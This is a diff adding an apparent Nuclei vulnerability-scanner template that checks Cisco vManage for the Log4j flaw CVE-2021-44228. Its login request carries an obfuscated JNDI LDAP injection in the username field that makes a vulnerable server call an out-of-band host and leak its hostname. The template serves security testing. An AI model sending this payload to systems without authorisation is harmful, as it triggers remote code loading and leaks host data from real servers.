@@ -1,0 +1,54 @@
+id: cisco-vmanage-log4j-rce
+info:
+  name: Cisco vManage (Log4j) - Remote Code Execution
+  severity: critical
+  tags:
+  - log4j
+  - cisco
+  - tenable
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - kev
+  - oast
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - '@timeout: 20s
+
+    POST /j_security_check HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Origin: {{BaseURL}}
+
+    Referer: {{BaseURL}}
+
+
+    j_username=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}}&j_password=admin&submit=Log+In
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <title>Cisco vManage</title>
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
+fingerprint:
+  technologies:
+  - cisco
